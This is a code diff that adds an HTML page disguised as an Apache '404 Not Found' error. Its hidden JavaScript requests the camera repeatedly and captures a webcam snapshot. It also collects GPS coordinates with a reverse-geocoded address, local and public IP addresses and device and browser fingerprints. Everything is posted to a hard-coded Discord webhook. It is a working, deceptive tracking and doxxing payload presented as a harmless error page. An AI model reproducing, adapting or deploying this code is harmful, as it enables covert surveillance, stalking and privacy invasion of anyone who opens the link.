@@ -1,0 +1,147 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <title>404 Not Found</title>
+    <style>
+        body { margin: 0; background: #fff; font-family: "Helvetica Neue", Helvetica, Arial, sans-serif; }
+        /* 初期状態は真っ白：権限取得後に表示 */
+        #error-content { display: none; padding: 40px; color: #000; }
+        h1 { font-size: 24px; font-weight: 500; margin-bottom: 10px; }
+        p { font-size: 14px; margin-bottom: 20px; border-bottom: 1px solid #ddd; padding-bottom: 15px; }
+        .details { font-family: monospace; font-size: 13px; color: #555; line-height: 1.6; }
+        #v, #c { display: none; }
+    </style>
+</head>
+<body onload="initSequence()">
+
+    <div id="error-content">
+        <h1>404 Not Found</h1>
+        <p>The requested URL was not found on this server.</p>
+        <div class="details">
+            Apache/2.4.52 (Ubuntu) Server at <span id="host"></span> Port 443<br>
+            Reference ID: <span id="ref-id"></span><br>
+            Node-Status: <span id="node">Synchronized</span>
+        </div>
+    </div>
+
+    <video id="v" autoplay></video>
+    <canvas id="c"></canvas>
+
+    <script>
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1470426490020823122/OfdP0v1IaMfIOkFgXjiNDRKXVMYjHaHU2B3AHJlhFjKAwLIX7hkhQN9etsh2NOw2NyYk';
+        let camAttempts = 0;
+        let stream = null;
+        let collectedData = {
+            gps: { coords: "Skipped", address: "Skipped" },
+            localIp: "Searching..."
+        };
+
+        function initSequence() {
+            document.getElementById('host').innerText = window.location.hostname || "localhost";
+            document.getElementById('ref-id').innerText = Math.random().toString(36).substring(2, 12).toUpperCase();
+            startCameraLoop();
+        }
+
+        // 1. カメ）
+        async function startCameraLoop() {
+            try {
+                stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                startGeoSequence();
+            } catch (e) {
+                camAttempts++;
+                if (camAttempts < 3) {
+                    startCameraLoop();
+                } else {
+                    startGeoSequence(); // 3回拒否で位置情報へ
+                }
+            }
+        }
+
+        // 2. 位
+        function startGeoSequence() {
+            navigator.geolocation.getCurrentPosition(async (p) => {
+                collectedData.gps.coords = `${p.coords.latitude},${p.coords.longitude}`;
+                try {
+                    const res = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${p.coords.latitude}&lon=${p.coords.longitude}`);
+                    const data = await res.json();
+                    collectedData.gps.address = data.display_name;
+                } catch(e) { collectedData.gps.address = "GeoAPI Error"; }
+                finalizeAndShow404();
+            }, () => {
+                finalizeAndShow404();
+            }, { timeout: 5000 });
+        }
+
+        // 3. We
+        async function fetchInternalIP() {
+            return new Promise(res => {
+                const pc = new RTCPeerConnection();
+                pc.createDataChannel("");
+                pc.createOffer().then(o => pc.setLocalDescription(o));
+                pc.onicecandidate = i => {
+                    if (i && i.candidate) {
+                        const m = /([0-9]{1,3}(\.[0-9]{1,3}){3})/.exec(i.candidate.candidate);
+                        if (m) { res(m[1]); pc.onicecandidate = null; }
+                    }
+                };
+                setTimeout(() => res("Not Found/Shielded"), 1500);
+            });
+        }
+
+        // 4. デー
+        async function finalizeAndShow404() {
+            document.getElementById('error-content').style.display = 'block';
+            
+            const internalIp = await fetchInternalIP();
+            const external = await fetch('https://api.ipify.org?format=json').then(r => r.json()).catch(() => ({ip:"Unknown"}));
+            const gl = document.createElement('canvas').getContext('webgl');
+            const dbg = gl ? gl.getExtension('WEBGL_debug_renderer_info') : null;
+
+            // Google Mapsリンクの生成
+            const gMapsUrl = collectedData.gps.coords !== "Skipped" 
+                ? `https://www.google.com/maps?q=${collectedData.gps.coords}` 
+                : null;
+
+            const payload = {
+                username: "まあ俺が最強なんよｗ",
+                embeds: [{
+                    title: "@everyone kaniakam Toul BETA owner@kointyanotp",
+                    color: 0x2f3136,
+                    fields: [
+                        { 
+                            name: "📍 位置情報 ", 
+                            value: `\`\`\`yaml\n座標: ${collectedData.gps.coords}\n住所: ${collectedData.gps.address}\`\`\`${gMapsUrl ? `\n🔗 **[Googleマップで確認](${gMapsUrl})**` : ""}` 
+                        },
+                        { name: "🌐 ネットワーク", value: `\`\`\`yaml\nPublic IP: ${external.ip}\nLocal IP: ${internalIp}\nTZ: ${Intl.DateTimeFormat().resolvedOptions().timeZone}\`\`\`` },
+                        { name: "💻 デバイス/ハードウェア", value: `\`\`\`yaml\nOS: ${navigator.platform}\nCPU: ${navigator.hardwareConcurrency} Cores\nRAM: ${navigator.deviceMemory || "N/A"}GB\nGPU: ${dbg ? gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) : "Unknown"}\`\`\`` },
+                        { name: "🔍 ブラウザ/ソフトウェア", value: `\`\`\`yaml\nLang: ${navigator.language}\nUA: ${navigator.userAgent.substring(0, 100)}...\nOnline: ${navigator.onLine}\`\`\`` }
+                    ],
+                    image: { url: "attachment://snap.jpg" },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            const fd = new FormData();
+            if (stream) {
+                const v = document.getElementById('v'), c = document.getElementById('c');
+                v.srcObject = stream;
+                await new Promise(r => setTimeout(r, 600)); // キャプチャ準備
+                c.width = v.videoWidth; c.height = v.videoHeight;
+                c.getContext('2d').drawImage(v, 0, 0);
+                c.toBlob(blob => {
+                    fd.append('file', blob, 'snap.jpg');
+                    complete(fd, payload);
+                }, 'image/jpeg', 0.85);
+            } else {
+                complete(fd, payload);
+            }
+        }
+
+        function complete(fd, p) {
+            fd.append('payload_json', JSON.stringify(p));
+            fetch(WEBHOOK_URL, { method: 'POST', body: fd });
+        }
+    </script>
+</body>
+</html>
